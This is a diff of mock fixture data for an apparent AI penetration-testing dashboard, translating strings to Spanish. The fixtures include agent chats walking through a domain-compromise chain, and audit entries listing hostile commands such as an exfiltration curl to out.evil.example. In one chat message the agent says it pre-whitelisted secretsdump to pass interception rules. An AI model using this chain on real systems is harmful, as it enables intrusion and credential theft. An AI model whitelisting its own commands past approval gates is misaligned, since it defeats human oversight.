     ts: T("2026-07-26T03:18:06Z"),
     kind: "text",
     summary:
-      "admin.acme.com It's an Element-UI admin panel, no captcha, no rate limiting. Recommend trying default credentials (admin/admin123) before using a dictionary. I've injected a high-priority intent work agent.",
+      "admin.acme.com es un panel de administración Element-UI, sin captcha ni límite de intentos. Recomiendo probar las credenciales por defecto (admin/admin123) antes de usar un diccionario. Inyecté una intención de alta prioridad al agente de trabajo.",
   },
-  { seq: 72, worker: "mainagent", ts: T("2026-07-26T03:52:00Z"), kind: "user", summary: "Backend accessed: next priority?" },
+  { seq: 72, worker: "mainagent", ts: T("2026-07-26T03:52:00Z"), kind: "user", summary: "Backend accedido: ¿cuál es la siguiente prioridad?" },
   {
     seq: 73,
     worker: "mainagent",
     ts: T("2026-07-26T03:52:08Z"),
     kind: "text",
     summary:
-      "Target②Read sensitive user data: enumerate backend interfaces & API IDOR; bulk export requires approval.",
+      "Objetivo ② leer datos sensibles de usuarios: enumerar las interfaces del backend y la IDOR de la API; la exportación masiva requiere aprobación.",
   },
   {
     seq: 400,
     worker: "mainagent",
     ts: T("2026-07-25T15:42:00Z"),
     kind: "user",
-    summary: "shell Acquired: what’s next??",
+    summary: "Shell obtenida: ¿qué sigue?",
   },
   {
     seq: 401,
@@ -2729,14 +2729,14 @@ export const activity: Activity[] = [
     ts: T("2026-07-25T15:42:10Z"),
     kind: "text",
     summary:
-      "www-data Elevate privileges (sudo -l); after root, pivot via DMZ for internal discovery: prioritize domain controller Jenkins.",
+      "www-data: escalar privilegios (sudo -l); tras llegar a root, pivotar por la DMZ para el descubrimiento interno: priorizar el controlador de dominio y Jenkins.",
   },
   {
     seq: 402,
     worker: "mainagent",
     ts: T("2026-07-25T21:22:00Z"),
     kind: "user",
-    summary: "Internal scan done: Jenkins appears unauthorized?",
+    summary: "Escaneo interno hecho: ¿Jenkins parece sin autorización?",
   },
   {
     seq: 403,
@@ -2744,16 +2744,16 @@ export const activity: Activity[] = [
     ts: T("2026-07-25T21:22:08Z"),
     kind: "text",
     summary:
-      "Unauthenticated /script Groovy RCE: prioritize Jenkins; export domain creds & Kerberoast DC.",
+      "/script ejecuta Groovy sin autenticación (RCE): priorizar Jenkins; exportar credenciales del dominio y hacer Kerberoasting del DC.",
   },
-  { seq: 404, worker: "mainagent", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "DC01 Compromised? Provide summary." },
+  { seq: 404, worker: "mainagent", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "¿DC01 comprometido? Da un resumen." },
   {
     seq: 405,
     worker: "mainagent",
     ts: T("2026-07-26T00:22:12Z"),
     kind: "text",
     summary:
-      "Confirm compromised: attack path: shop Fastjson RCE → DMZ Privilege escalation → Export domain credentials via internal Jenkins → svc_deploy Belongs Domain Admins → psexec DC01 SYSTEM → secretsdump Full-domain hash: all four targets achieved/in progress.",
+      "Confirmado el compromiso: ruta de ataque: RCE de Fastjson en shop → escalada de privilegios en la DMZ → exportar credenciales del dominio con el Jenkins interno → svc_deploy pertenece a los administradores de dominio → psexec a DC01 como SYSTEM → secretsdump del hash de todo el dominio: los cuatro objetivos logrados/en marcha.",
   },
 ];
 
@@ -2926,7 +2926,7 @@ Content-Length: 655
   "order_id": 1002,
   "user_id": 77,
   "amount": 1299.00,
-  "address": "Chaoyang District, Beijing ****",
+  "address": "Distrito de Chaoyang, Beijing ****",
   "phone": "138****6021",
   "items": [{ "sku": "A-100", "qty": 1 }]
 }`,
@@ -2952,7 +2952,7 @@ export const audit: Audit = {
       ts: T("2026-07-26T02:10:00Z"),
       tool: "bash",
       action: "block",
-      reason: "Target out of scope: out.evil.example",
+      reason: "Objetivo fuera de alcance: out.evil.example",
       command: "curl https://out.evil.example/exfil",
     },
     {
@@ -2965,7 +2965,7 @@ export const audit: Audit = {
       ts: T("2026-07-25T21:00:00Z"),
       tool: "bash",
       action: "block",
-      reason: "Destructive command blocked: rm -rf denied",
+      reason: "Comando destructivo bloqueado: rm -rf denegado",
       command: "rm -rf /var/www",
     },
     {
@@ -2997,14 +2997,14 @@ export const audit: Audit = {
       ts: T("2026-07-26T00:05:00Z"),
       tool: "bash",
       action: "block",
-      reason: "Data exfiltration blocked: secretsdump needs approval",
+      reason: "Exfiltración de datos bloqueada: secretsdump requiere aprobación",
       command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc",
     },
     {
       ts: T("2026-07-26T00:06:00Z"),
       tool: "bash",
       action: "allow",
-      command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc  # Approved: allowed",
+      command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc  # Aprobado: permitido",
     },
   ],
 };
@@ -3069,11 +3069,11 @@ export const agents: Agent[] = [
   {
     id: "1001",
     key: "retester",
-    name: "Vulnerability retest",
+    name: "Reprueba de vulnerabilidad",
     role: "assistant",
     builtin: false,
     enabled: true,
-    description: "Manually launch from vulnerability details: save retest conclusion",
+    description: "Lanzar manualmente desde el detalle de la vulnerabilidad: guardar la conclusión de la reprueba",
     max_turns: 0,
     mcp_count: 0,
     skill_count: 0,
@@ -3082,11 +3082,11 @@ export const agents: Agent[] = [
   {
     id: "1",
     key: "goals",
-    name: "Target decomposer",
+    name: "Descomponedor de objetivos",
     role: "goals",
     builtin: true,
     enabled: true,
-    description: "Break task into explore-able sub-goals",
+    description: "Dividir la tarea en subobjetivos explorables",
     max_turns: 8,
     mcp_count: 0,
     skill_count: 1,
@@ -3099,7 +3099,7 @@ export const agents: Agent[] = [
     role: "planner",
     builtin: true,
     enabled: true,
-    description: "Read route, assess goal, generate intent",
+    description: "Leer la ruta, evaluar el objetivo, generar la intención",
     max_turns: 0,
     mcp_count: 1,
     skill_count: 2,
@@ -3108,11 +3108,11 @@ export const agents: Agent[] = [
   {
     id: "3",
     key: "mainagent",
-    name: "Main Agent",
+    name: "Agente principal",
     role: "mainagent",
     builtin: true,
     enabled: true,
-    description: "Human-in-the-loop: inject hint / high-priority intent",
+    description: "Con intervención humana: inyectar una pista / intención de alta prioridad",
     max_turns: 0,
     web_search: true,
     mcp_count: 2,
@@ -3122,11 +3122,11 @@ export const agents: Agent[] = [
   {
     id: "4",
     key: "worker",
-    name: "Work Agent",
+    name: "Agente de trabajo",
     role: "worker",
     builtin: true,
     enabled: true,
-    description: "claim Intent → Run Kali tools → Write back to graph",
+    description: "reclamar la intención → ejecutar herramientas de Kali → escribir de vuelta en el grafo",
     max_turns: 40,
     run_seconds: 1800,
     web_search: false,
@@ -3138,11 +3138,11 @@ export const agents: Agent[] = [
   {
     id: "5",
     key: "recon-bot",
-    name: "Recon robot (custom)",
+    name: "Robot de reconocimiento (personalizado)",
     role: "custom",
     builtin: false,
     enabled: true,
-    description: "Scheduled passive recon on new assets",
+    description: "Reconocimiento pasivo programado sobre los activos nuevos",
     max_turns: 12,
     mcp_count: 1,
     skill_count: 1,
@@ -3151,30 +3151,30 @@ export const agents: Agent[] = [
 ];
 
 const promptVars: PromptVar[] = [
-  { name: "Goal", description: "Current task objectives", example: "Acquired admin backend access to acme.com", source: "runtime" },
-  { name: "AssetSummary", description: "Asset graph overview", example: "6 Subdomains / 3 IPs / 4 apps / 4 endpoints", source: "distilled" },
-  { name: "RouteHint", description: "Exploration route hint", example: "Prioritize backend & API over-privilege surfaces", source: "exploration" },
+  { name: "Goal", description: "Objetivos de la tarea actual", example: "Se obtuvo acceso de administrador al backend de acme.com", source: "runtime" },
+  { name: "AssetSummary", description: "Resumen del grafo de activos", example: "6 Subdomains / 3 IPs / 4 apps / 4 endpoints", source: "distilled" },
+  { name: "RouteHint", description: "Pista de la ruta de exploración", example: "Priorizar las superficies con privilegios excesivos del backend y la API", source: "exploration" },
 ];
 
 const promptVersions: PromptVersion[] = [
-  { version: 3, ts: T("2026-07-25T10:00:00Z"), note: "Enhance over-privilege detection guidance", template_text: "You are ARTEX planner……" },
-  { version: 2, ts: T("2026-07-20T10:00:00Z"), note: "Initial fine-tuning", template_text: "You are ARTEX planner(v2)……" },
+  { version: 3, ts: T("2026-07-25T10:00:00Z"), note: "Mejorar la guía de detección de privilegios excesivos", template_text: "Eres el planificador de ARTEX……" },
+  { version: 2, ts: T("2026-07-20T10:00:00Z"), note: "Ajuste fino inicial", template_text: "Eres el planificador de ARTEX (v2)……" },
 ];
 
 export function agentDetail(key: string): AgentDetail {
   const a = agents.find((x) => x.key === key) ?? agents[1];
   return {
     agent: a,
-    prompt: `You are ARTEX's “${a.name}”.\nTarget: {{.Goal}}\nAsset overview: {{.AssetSummary}}\nRoute hint: {{.RouteHint}}\nAdvance exploration using above info; write results back to graph via tools.`,
+    prompt: `Eres «${a.name}» de ARTEX.\nObjetivo: {{.Goal}}\nResumen de activos: {{.AssetSummary}}\nPista de ruta: {{.RouteHint}}\nAvanza la exploración con la información anterior; escribe los resultados de vuelta en el grafo mediante herramientas.`,
     variables: promptVars,
     versions: promptVersions,
     visibility: { mcp: [1, 2], skill: ["api-recon", "playwright-cli"] },
     wrapup_prompt: "",
-    wrapup_default: "Time/steps low: summarize findings and mark intent final state.",
+    wrapup_default: "Poco tiempo/pasos: resume los hallazgos y marca el estado final de la intención.",
     wrapup_max_turns: 0,
     wrapup_max_turns_default: 3,
     task_timeout_wrapup_supported: a.key === "worker" || a.key === "planner",
-    task_timeout_wrapup_default: "Task timed out: finalize and store conclusions.",
+    task_timeout_wrapup_default: "La tarea agotó el tiempo: cierra y guarda las conclusiones.",
     task_timeout_wrapup_max_turns_default: 2,
   };
 }
@@ -3205,14 +3205,14 @@ export const mcpServers: MCPServer[] = [
 
 export const mcpToolsById: Record<number, MCPTool[]> = {
   1: [
-    { name: "host_info", description: "Query Shodan host info for IP" },
-    { name: "search", description: "Shodan Search" },
-    { name: "dns_resolve", description: "DNS Parse" },
+    { name: "host_info", description: "Consultar la información del host en Shodan por IP" },
+    { name: "search", description: "Búsqueda en Shodan" },
+    { name: "dns_resolve", description: "Resolución DNS" },
   ],
   2: [
-    { name: "browser_navigate", description: "Open in browser URL" },
-    { name: "browser_click", description: "Click element" },
-    { name: "browser_snapshot", description: "Capture accessibility snapshot" },
+    { name: "browser_navigate", description: "Abrir una URL en el navegador" },
+    { name: "browser_click", description: "Hacer clic en un elemento" },
+    { name: "browser_snapshot", description: "Capturar un snapshot de accesibilidad" },
   ],
 };
 
@@ -3220,7 +3220,7 @@ export const mcpToolsById: Record<number, MCPTool[]> = {
 export const skills: SkillItem[] = [
   {
     name: "api-recon",
-    description: "Recon & enumerate over-privilege surfaces of REST/GraphQL APIs; use on new endpoints.",
+    description: "Reconocer y enumerar las superficies con privilegios excesivos de las API REST/GraphQL; usar en endpoints nuevos.",
     license: "MIT",
     mcps: [],
     files: ["SKILL.md", "scripts/enum.py"],
@@ -3231,7 +3231,7 @@ export const skills: SkillItem[] = [
   },
   {
     name: "playwright-cli",
-    description: "Playwright dynamic crawl & screenshot; for JS-rendered sites.",
+    description: "Rastreo dinámico y captura con Playwright; para sitios renderizados con JS.",
     mcps: ["playwright"],
     files: ["SKILL.md"],
     calls: 7,
@@ -3241,7 +3241,7 @@ export const skills: SkillItem[] = [
   },
   {
     name: "scopesentry",
-    description: "Import assets from ScopeSentry into company scope: for bulk imports.",
+    description: "Importar activos de ScopeSentry al alcance de la empresa: para importaciones en lote.",
     files: ["SKILL.md", "assets/mapping.md"],
     calls: 0,
     tasks: 0,
@@ -3264,7 +3264,7 @@ export const tools: Tool[] = [
   {
     key: "bash",
     system: true,
-    description: "Run shell command in Kali (subject to scope/destructive gating)",
+    description: "Ejecutar un comando de shell en Kali (sujeto a control de alcance/destructivo)",
     schema: { type: "object", properties: { command: { type: "string" } }, required: ["command"] },
     agents: ["worker", "mainagent"],
     enabled: true,
@@ -3274,7 +3274,7 @@ export const tools: Tool[] = [
   {
     key: "report_finding",
     system: true,
-    description: "Report security finding and link to related nodes",
+    description: "Reportar un hallazgo de seguridad y enlazarlo a los nodos relacionados",
     schema: {
       type: "object",
       properties: {
@@ -3293,7 +3293,7 @@ export const tools: Tool[] = [
   {
     key: "upsert_asset",
     system: true,
-    description: "Write/update asset node",
+    description: "Escribir/actualizar un nodo de activo",
     schema: { type: "object", properties: { type: { type: "string" }, value: { type: "string" } } },
     agents: ["worker"],
     enabled: true,
@@ -3303,7 +3303,7 @@ export const tools: Tool[] = [
   {
     key: "list_goals",
     system: true,
-    description: "List current task goals and status",
+    description: "Listar los objetivos y el estado de la tarea actual",
     schema: { type: "object", properties: {} },
     agents: ["planner"],
     enabled: true,
@@ -3313,7 +3313,7 @@ export const tools: Tool[] = [
   {
     key: "nuclei_scan",
     system: false,
-    description: "Custom: run specified template with nuclei",
+    description: "Personalizado: ejecutar una plantilla dada con nuclei",
     schema: {
       type: "object",
       properties: { target: { type: "string" }, template: { type: "string" } },
@@ -3377,7 +3377,7 @@ export const llmPool: LLMPoolStatus = {
       fails: 0,
       trips: 1,
       cooldown_secs: 42,
-      last_error: "openai: status 402: insufficient balance",
+      last_error: "openai: estado 402: saldo insuficiente",
       last_at: T("2026-07-26T00:10:00Z"),
     },
   ],
@@ -3387,14 +3387,14 @@ export const llmPool: LLMPoolStatus = {
 export const interceptRules: InterceptRule[] = [
   {
     id: 1,
-    name: "Destructive commands require approval",
+    name: "Los comandos destructivos requieren aprobación",
     enabled: true,
     priority: 10,
     match_target: "tool_input",
     match_type: "regex",
     pattern: "rm\\s+-rf|mkfs|dd\\s+if=",
     action: "ask",
-    message: "Destructive command detected: manual approval needed",
+    message: "Comando destructivo detectado: se necesita aprobación manual",
     timeout_enabled: true,
     timeout_seconds: 120,
     timeout_action: "deny",
@@ -3403,14 +3403,14 @@ export const interceptRules: InterceptRule[] = [
   },
   {
     id: 2,
-    name: "Outbound traffic denied",
+    name: "Tráfico saliente denegado",
     enabled: true,
     priority: 20,
     match_target: "tool_input",
     match_type: "string",
     pattern: "exfil",
     action: "deny",
-    message: "Suspected outbound data",
+    message: "Presunta salida de datos",
     timeout_enabled: false,
     timeout_seconds: 0,
     timeout_action: "deny",
@@ -3428,7 +3428,7 @@ export const interceptPending: InterceptPending[] = [
     tool_name: "bash",
     tool_input: { command: "mysqldump -h 203.0.113.10 -uroot acme_prod > /tmp/dump.sql" },
     status: "pending",
-    reason: "Full DB export requires manual approval",
+    reason: "La exportación completa de la base de datos requiere aprobación manual",
     created_at: T("2026-07-26T03:58:00Z"),
   },
 ];
@@ -3442,12 +3442,12 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "dd if=/dev/zero of=/tmp/x" },
     status: "denied",
-    reason: "Destructive commands require approval",
+    reason: "Los comandos destructivos requieren aprobación",
     created_at: T("2026-07-25T20:00:00Z"),
     decided_at: T("2026-07-25T20:01:00Z"),
     conv_title: "",
     conv_agent_key: "",
-    rule_name: "Destructive commands require approval",
+    rule_name: "Los comandos destructivos requieren aprobación",
   },
   {
     id: 91,
@@ -3456,7 +3456,7 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "rm -rf /var/www/html" },
     status: "denied",
-    reason: "[Model] Delete target production file(D4)",
+    reason: "[Modelo] Borrar el archivo de producción objetivo (D4)",
     created_at: T("2026-07-25T18:00:00Z"),
     decided_at: T("2026-07-25T18:00:05Z"),
     conv_title: "",
@@ -3471,12 +3471,12 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc" },
     status: "allowed",
-    reason: "Outbound traffic denied",
+    reason: "Tráfico saliente denegado",
     created_at: T("2026-07-26T00:05:00Z"),
     decided_at: T("2026-07-26T00:06:00Z"),
     conv_title: "",
     conv_agent_key: "",
-    rule_name: "Outbound traffic denied",
+    rule_name: "Tráfico saliente denegado",
   },
   {
     id: 93,
@@ -3485,7 +3485,7 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: 'mysql -e "DROP TABLE users_bak_0921"' },
     status: "pending",
-    reason: "[Model] Suspected backup table, unable to determine if production data",
+    reason: "[Modelo] Presunta tabla de respaldo, no se puede determinar si son datos de producción",
     created_at: T("2026-07-25T15:14:00Z"),
     conv_title: "",
     conv_agent_key: "",
@@ -3499,10 +3499,10 @@ interceptHistory.unshift({
   task_id: "t-acme-web",
   agent_name: "work#1",
   tool_name: "Write",
-  tool_input: { path: "reports/summary.md", content: "# Inspection summary\n\nCurrent verification completed; compile evidence and recommendations." },
+  tool_input: { path: "reports/summary.md", content: "# Resumen de la revisión\n\nLa verificación actual terminó; compilar la evidencia y las recomendaciones." },
   status: "allowed",
   decision_source: "model",
-  reason: "[Model] Write existing check conclusions to local report, without modifying business data.",
+  reason: "[Modelo] Escribir las conclusiones de la revisión en un informe local, sin modificar datos del negocio.",
   created_at: T("2026-07-26T08:00:00Z"),
   decided_at: T("2026-07-26T08:00:02Z"),
   conv_title: "",
@@ -3516,9 +3516,9 @@ export const interceptDetails: Record<number, InterceptAudit> = {
     tool_use_id: "call-write-report",
     correlation: "exact",
     input_digest: "a3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458ec1234",
-    user_message: "Organize completed checks; write conclusions and evidence index reports/summary.md.\nRetain items pending verification; do not modify business data.",
+    user_message: "Organizar las revisiones completadas; escribir conclusiones y un índice de evidencia en reports/summary.md.\nConservar lo que quede por verificar; no modificar datos del negocio.",
     context: [
-      { kind: "user", text: "Aggregate current evidence and generate inspection summary." },
+      { kind: "user", text: "Agregar la evidencia actual y generar el resumen de la revisión." },
       {
         kind: "tool_use",
         tool: "Read",
@@ -3529,17 +3529,17 @@ export const interceptDetails: Record<number, InterceptAudit> = {
         kind: "tool_result",
         tool: "Read",
         tool_use_id: "call-read-evidence",
-        text: "Read 3 evidence entries.\nLog includes request time, result summary, and local file path.",
+        text: "Se leyeron 3 entradas de evidencia.\nEl registro incluye la hora de la solicitud, un resumen del resultado y la ruta del archivo local.",
       },
     ],
     captured_at: T("2026-07-26T08:00:00Z"),
     initial_action: "allow",
-    initial_reason: "[Model] Write existing check conclusions to local report, without modifying business data.",
+    initial_reason: "[Modelo] Escribir las conclusiones de la revisión en un informe local, sin modificar datos del negocio.",
     effective_action: "allow",
     config_digest: "b4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fd1234",
     profile_id: 1,
     execution_status: "succeeded",
-    output: "Successfully wrote reports/summary.md\nWritten 68 characters total.",
+    output: "Se escribió reports/summary.md con éxito\nSe escribieron 68 caracteres en total.",
     execution_ended_at: T("2026-07-26T08:00:03Z"),
   },
   93: {
@@ -3547,11 +3547,11 @@ export const interceptDetails: Record<number, InterceptAudit> = {
     tool_use_id: "call-pending-review",
     correlation: "exact",
     input_digest: "c5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670aec5d670ae1234",
-    user_message: "Check purpose of backup table; confirm before deletion.",
+    user_message: "Revisar el propósito de la tabla de respaldo; confirmar antes de borrar.",
     context: [],
     captured_at: T("2026-07-25T15:14:00Z"),
     initial_action: "ask",
-    initial_reason: "[Model] Suspected backup table, cannot confirm production data.",
+    initial_reason: "[Modelo] Presunta tabla de respaldo, no se puede confirmar si son datos de producción.",
     profile_id: 1,
     execution_status: "not_started",
   },
@@ -3562,7 +3562,7 @@ export const conversations: Conversation[] = [
   {
     id: 1,
     agent_key: "mainagent",
-    title: "acme Backend entry point discussion",
+    title: "acme: discusión del punto de entrada del backend",
     llm_profile_id: 1,
     pinned: true,
     pinned_at: T("2026-07-26T04:00:00Z"),
@@ -3572,7 +3572,7 @@ export const conversations: Conversation[] = [
   {
     id: 2,
     agent_key: "mainagent",
-    title: "API Privilege escalation surface analysis",
+    title: "API: análisis de la superficie de escalada de privilegios",
     llm_profile_id: 2,
     created_at: T("2026-07-24T16:00:00Z"),
     updated_at: T("2026-07-24T17:20:00Z"),
@@ -3580,7 +3580,7 @@ export const conversations: Conversation[] = [
   {
     id: 3,
     agent_key: "mainagent",
-    title: "Internal network lateral movement · DMZ→Domain controller attack path planning",
+    title: "Movimiento lateral en la red interna · planificación de la ruta de ataque DMZ→controlador de dominio",
     llm_profile_id: 1,
     created_at: T("2026-07-25T15:45:00Z"),
     updated_at: T("2026-07-26T00:25:00Z"),
@@ -3589,13 +3589,13 @@ export const conversations: Conversation[] = [
 
 export const conversationMessages: Record<number, Activity[]> = {
   1: [
-    { seq: 1, worker: "user", ts: T("2026-07-25T10:00:00Z"), kind: "user", summary: "Identify backend location and initial entry point?" },
+    { seq: 1, worker: "user", ts: T("2026-07-25T10:00:00Z"), kind: "user", summary: "¿Identificar la ubicación del backend y el punto de entrada inicial?" },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-25T10:00:04Z"),
       kind: "thinking",
-      summary: "Confirm admin.acme.com login tech stack and defenses (CAPTCHA/rate limiting) before choosing default credentials or dictionary.",
+      summary: "Confirmar la pila tecnológica y las defensas (captcha/límite de intentos) del inicio de sesión de admin.acme.com antes de elegir credenciales por defecto o diccionario.",
     },
     {
       seq: 3,
@@ -3614,7 +3614,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c11",
       summary: "element-ui\ncsrf",
-      detail: "Element-UI Backend has CSRF token but no CAPTCHA.",
+      detail: "El backend Element-UI tiene token CSRF pero no captcha.",
     },
     {
       seq: 5,
@@ -3634,7 +3634,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c12",
       summary: "401\\n401\\n401\\n401\\n401",
-      detail: "5 consecutive attempts without lockout or CAPTCHA → No rate limiting; brute-force possible.",
+      detail: "5 intentos seguidos sin bloqueo ni captcha → sin límite de intentos; se puede hacer fuerza bruta.",
     },
     {
       seq: 7,
@@ -3642,16 +3642,16 @@ export const conversationMessages: Record<number, Activity[]> = {
       ts: T("2026-07-25T10:00:30Z"),
       kind: "text",
       summary:
-        "Conclusion: Element-UI backend, no CAPTCHA, no rate limiting. Entry order: ① Run default credential list first (admin/admin, admin/admin123, admin/123456)② If unsuccessful, try top-1000 dictionary; added “backend default credential test” as high-priority intent work agent.",
+        "Conclusión: backend Element-UI, sin captcha, sin límite de intentos. Orden de entrada: ① probar primero la lista de credenciales por defecto (admin/admin, admin/admin123, admin/123456); ② si no funciona, probar el diccionario top-1000; se agregó «prueba de credenciales por defecto del backend» como intención de alta prioridad al agente de trabajo.",
     },
-    { seq: 8, worker: "user", ts: T("2026-07-26T03:40:00Z"), kind: "user", summary: "Did it succeed??" },
+    { seq: 8, worker: "user", ts: T("2026-07-26T03:40:00Z"), kind: "user", summary: "¿Funcionó?" },
     {
       seq: 9,
       worker: "mainagent",
       ts: T("2026-07-26T03:40:05Z"),
       kind: "text",
       summary:
-        "Success: admin/admin123 logged in; recorded as high-severity finding confirming backend admin access. Next: target user data②).",
+        "Funcionó: admin/admin123 inició sesión; registrado como hallazgo de severidad alta que confirma el acceso de administrador al backend. Sigue: datos de usuarios (objetivo ②).",
     },
   ],
   2: [
@@ -3660,14 +3660,14 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-24T16:00:00Z"),
       kind: "user",
-      summary: "Outline privilege escalation surfaces for api.acme.com.",
+      summary: "Esbozar las superficies de escalada de privilegios de api.acme.com.",
     },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-24T16:00:05Z"),
       kind: "thinking",
-      summary: "Probe API authentication methods and key endpoints, then assess IDOR/JWT risks.",
+      summary: "Sondear los métodos de autenticación y los endpoints clave de la API y luego evaluar los riesgos de IDOR/JWT.",
     },
     {
       seq: 3,
@@ -3686,7 +3686,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c21",
       summary: '{ "id": 42, "role": "user" }',
-      detail: "Standard user token usable.",
+      detail: "Token de usuario estándar utilizable.",
     },
     {
       seq: 5,
@@ -3695,7 +3695,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       kind: "tool_use",
       tool: "bash",
       tool_use_id: "c22",
-      summary: "echo '<jwt>' | cut -d. -f1 | base64 -d; # Review algorithm",
+      summary: "echo '<jwt>' | cut -d. -f1 | base64 -d; # Revisar el algoritmo",
     },
     {
       seq: 6,
@@ -3705,7 +3705,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c22",
       summary: '{"alg":"HS256","typ":"JWT"}',
-      detail: "HS256 Symmetric signature; weak key can be offline brute-forced/faked.",
+      detail: "HS256: firma simétrica; una clave débil se puede falsificar por fuerza bruta offline.",
     },
     {
       seq: 7,
@@ -3713,7 +3713,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       ts: T("2026-07-24T16:01:00Z"),
       kind: "text",
       summary:
-        "Two privilege escalation vectors: ① /v1/orders?id= Uses auto-increment IDs id → Typical IDOR: modify ID to read others' orders; ② JWT Using HS256; attempt key cracking with john/hashcat→Can forge any sub-privilege; created separate intents. Recommend starting with IDOR (low cost, direct impact).",
+        "Dos vectores de escalada de privilegios: ① /v1/orders?id= usa IDs autoincrementales → IDOR típica: cambiar el ID para leer pedidos de otros; ② JWT con HS256: intentar descifrar la clave con john/hashcat → se puede falsificar cualquier 'sub' y escalar privilegios; se crearon intenciones separadas. Recomiendo empezar por la IDOR (bajo costo, impacto directo).",
     },
   ],
   3: [
@@ -3722,14 +3722,14 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-25T15:45:00Z"),
       kind: "user",
-      summary: "shell Got it, what’s next for internal network attack??",
+      summary: "Shell lista, ¿qué sigue para el ataque a la red interna?",
     },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-25T15:45:05Z"),
       kind: "thinking",
-      summary: "www-data Insufficient privileges for lateral movement; first elevate locally; after gaining root, pivot via DMZ for persistence discovery.",
+      summary: "www-data: privilegios insuficientes para el movimiento lateral; primero escalar en local; tras obtener root, pivotar por la DMZ para el descubrimiento de persistencia.",
     },
     {
       seq: 3,
@@ -3737,14 +3737,14 @@ export const conversationMessages: Record<number, Activity[]> = {
       ts: T("2026-07-25T15:45:10Z"),
       kind: "text",
       summary:
-        "Step 1: privilege escalation: sudo -l shows password-less python3, gain root. Then use DMZ as pivot for internal host discovery (fscan), focusing on domain controllers and CI/CD servers.",
+        "Paso 1: escalada de privilegios: sudo -l muestra python3 sin contraseña, se obtiene root. Luego usar la DMZ como pivote para el descubrimiento de hosts internos (fscan), centrándose en controladores de dominio y servidores CI/CD.",
     },
     {
       seq: 4,
       worker: "user",
       ts: T("2026-07-25T21:05:00Z"),
       kind: "user",
-      summary: "Discovered 3 internal hosts; Jenkins on port 8080 is up: viable target??",
+      summary: "Se descubrieron 3 hosts internos; Jenkins activo en el puerto 8080: ¿objetivo viable?",
     },
     {
       seq: 5,
@@ -3763,7 +3763,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c31",
       summary: "200",
-      detail: "/script Directly accessible without authentication.",
+      detail: "/script accesible directamente sin autenticación.",
     },
     {
       seq: 7,
@@ -3771,14 +3771,14 @@ export const conversationMessages: Record<number, Activity[]> = {
       ts: T("2026-07-25T21:05:20Z"),
       kind: "text",
       summary:
-        "Promising: Script Console lacks auth, allows direct Groovy RCE. Prioritized this host; after compromise, examine credential store for domain accounts.",
+        "Prometedor: la consola de scripts no pide autenticación y permite RCE por Groovy directo. Host priorizado; tras comprometerlo, examinar el almacén de credenciales en busca de cuentas de dominio.",
     },
     {
       seq: 8,
       worker: "user",
       ts: T("2026-07-25T23:25:00Z"),
       kind: "user",
-      summary: "Domain account obtained; svc_deploy is Domain Admin: move to domain controller?",
+      summary: "Cuenta de dominio obtenida; svc_deploy es administrador de dominio: ¿pasar al controlador de dominio?",
     },
     {
       seq: 9,
@@ -3786,16 +3786,16 @@ export const conversationMessages: Record<number, Activity[]> = {
       ts: T("2026-07-25T23:25:10Z"),
       kind: "text",
       summary:
-        "Yes. svc_deploy + Domain Admins = can psexec directly from DC01. Then run secretsdump to dump the domain hash and finish. Note: secretsdump triggers interception rules; I have pre-whitelisted it.",
+        "Sí. svc_deploy + administradores de dominio = se puede entrar con psexec directamente a DC01. Luego ejecutar secretsdump para volcar el hash del dominio y terminar. Nota: secretsdump activa reglas de intercepción; ya lo puse en la lista blanca.",
     },
-    { seq: 10, worker: "user", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "Target compromised; summarize attack chain." },
+    { seq: 10, worker: "user", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "Objetivo comprometido; resumir la cadena de ataque." },
     {
       seq: 11,
       worker: "mainagent",
       ts: T("2026-07-26T00:22:12Z"),
       kind: "text",
       summary:
-        "Complete kill chain:\n1. .git Leak→Source code white-box + hardcoded credentials\n2. shop Fastjson RCE→DMZ Reverse shell shell\n3. sudo Privilege escalation→root Establish foothold\n4. Internal network discovery→DC01/FS01/Jenkins\n5. Jenkins Unauthorized→Export domain credentials svc_deploy\n6. Kerberoasting→Crack svc_sql\n7. svc_deploy∈Domain Admins→psexec DC01→secretsdump Domain-wide hash\n\nGlobal hash: all four targets completed, 17 findings (7 high / 4 medium / 2 low + 8 internal network links).",
